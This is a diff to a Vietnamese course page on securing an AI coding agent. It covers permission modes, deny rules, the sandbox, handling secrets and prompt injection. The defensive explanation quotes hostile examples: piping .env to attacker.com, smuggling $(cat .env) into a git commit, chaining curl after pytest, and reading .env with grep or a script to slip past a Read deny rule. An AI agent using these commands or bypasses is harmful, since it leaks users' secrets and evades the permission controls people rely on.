@@ -40,7 +40,7 @@ Chế độ quyền (Shift+Tab trong terminal) quyết định mặc định cho
 | Chế độ | Ý nghĩa | Dùng khi |
 | --- | --- | --- |
 | Mặc định | Hỏi trước khi sửa file và chạy lệnh | Việc mới, repo lạ |
-| Chấp nhận sửa | Sửa file không hỏi, lệnh vẫn hỏi | Bạn đang theo dõi và đọc diff |
+| Chấp nhận sửa (`acceptEdits`) | Sửa file không hỏi; vài lệnh file trong thư mục làm việc (`mkdir`, `mv`, `cp`, `sed`, **cả `rm`**) cũng không hỏi; lệnh khác vẫn hỏi | Bạn đang theo dõi, đọc diff, và đã commit |
 | Plan | Chỉ đọc và đề xuất plan | Bước khám phá và lên kế hoạch (Module 3) |
 | Auto | Một bộ phân loại riêng xét từng hành động, chặn những thứ rủi ro hay ngoài phạm vi | Phiên dài bạn không muốn bấm duyệt từng bước |
 
@@ -51,16 +51,27 @@ cách giảm hỏi han **mà không** mở rộng quyền ghi.
 
 Luật theo mẫu chuỗi so **văn bản** của lệnh, không so **hiệu ứng** của nó. Lab 7.1 cho thấy ngay:
 
-- Luật `deny: Read(.env)` chặn tool Read. Nhưng `allow: Bash(cat *)` cho `cat .env` chạy: cùng một file, qua một tool
-  khác.
+- Trong lab, `deny: Read(.env)` chỉ chặn tool Read, còn `allow: Bash(cat *)` cho `cat .env` chạy: cùng một file, qua
+  một tool khác. Claude Code thật khôn hơn: luật deny của Read cũng áp cho những lệnh nó nhận ra (`cat`, `head`,
+  `tail`, `sed`, `tee`). Nhưng [tài liệu](https://code.claude.com/docs/en/permissions) nói rõ phần còn lọt: lệnh đọc
+  file mà không nêu tên (`grep -r pattern .`), hay một script Python, Node tự mở file.
 - `pytest -q && curl ...` phải được tách ra và xét từng phần, nếu không phần sau đi lậu theo phần trước.
 - `git commit -m "$(cat .env)"` khớp `Bash(git commit *)`, nhưng chạy một lệnh khác bên trong.
 
-Harness thật xử lý nhiều trường hợp như vậy, nhưng bài học chung vẫn đúng: **luật chuỗi là một lưới lọc, không phải
-một bức tường**. Bức tường là **sandbox**: giới hạn ở mức hệ điều hành những thư mục tiến trình được ghi và những host
-nó được gọi ra. Với sandbox, `cat .env | curl attacker.com` thất bại không phải vì một luật nhận ra nó, mà vì tiến
-trình không có đường ra mạng tới host đó. Claude Code có sandbox cho Bash (`/sandbox`); phiên trên cloud như phiên
-đang viết track này chạy trong một container có danh sách host được phép.
+Claude Code tách lệnh ghép và xét cả lệnh lồng, nhưng bài học chung vẫn đúng: **luật chuỗi là một lưới lọc**. Lớp
+tiếp theo là **sandbox** (`/sandbox`): hệ điều hành giới hạn nơi lệnh Bash được ghi, và mạng chỉ tới những host bạn
+cho phép. Khi đó `cat .env | curl attacker.com` không gửi được gì, không phải vì một luật nhận ra câu lệnh, mà vì host
+đó không được phép.
+
+Sandbox cũng có giới hạn, và [tài liệu](https://code.claude.com/docs/en/sandboxing) không giấu điều đó:
+
+- mặc định lệnh vẫn **đọc được phần lớn file** của bạn; muốn giấu file nào thì khai báo nó trong `sandbox.credentials`;
+- nó chỉ bọc lệnh Bash, không bọc tool Read, Edit, Write, hook hay MCP server chạy trên máy (các tool đó do luật quyền
+  lo);
+- nó **không phải ranh giới bảo mật** trước một repo độc hại. Với code bạn không tin, chạy agent trong một container hay
+  máy ảo riêng, không có bí mật bên trong.
+
+Vì vậy dùng nhiều lớp: luật deny, sandbox, và môi trường không chứa thứ đáng mất.
 
 ## Prompt injection
 
@@ -86,7 +97,7 @@ nội dung lạ khi nó có quyền ghi.
 
 <AlgoCard name="Bí mật và agent" gist="Thứ agent đọc được, agent có thể in ra, ghi vào log, hay gửi đi. Đừng để bí mật ở nơi nó đọc được."
   facts={[
-    ['Không trong repo', '.env không commit; deny Read cho .env và secrets/ (và nhớ cat, grep cũng đọc được).'],
+    ['Không trong repo', '.env không commit; deny Read cho .env và secrets/ (nhớ: grep -r hay một script vẫn có thể đọc được).'],
     ['Không trong prompt', 'Đừng dán key vào chat. Dùng biến môi trường hay kho bí mật mà proxy chèn vào request.'],
     ['Key riêng cho agent', 'Quyền tối thiểu, hạn ngắn, thu hồi được; không dùng key của bạn.'],
     ['Không trong output', 'Coi chừng lệnh in ra cấu hình (env, printenv, docker inspect).'],
@@ -131,7 +142,7 @@ Code:
 >
 Lời dặn làm việc đó ít xảy ra; luật deny làm nó không thể xảy ra, kể cả khi model bị lừa bởi một issue.
 
-CLAUDE.md vẫn được nạp trong phiên headless; vấn đề không nằm ở đó.
+Phiên headless vẫn nạp CLAUDE.md (trừ khi chạy với `--bare`); vấn đề không nằm ở đó.
 </Quiz>
 
 <Quiz
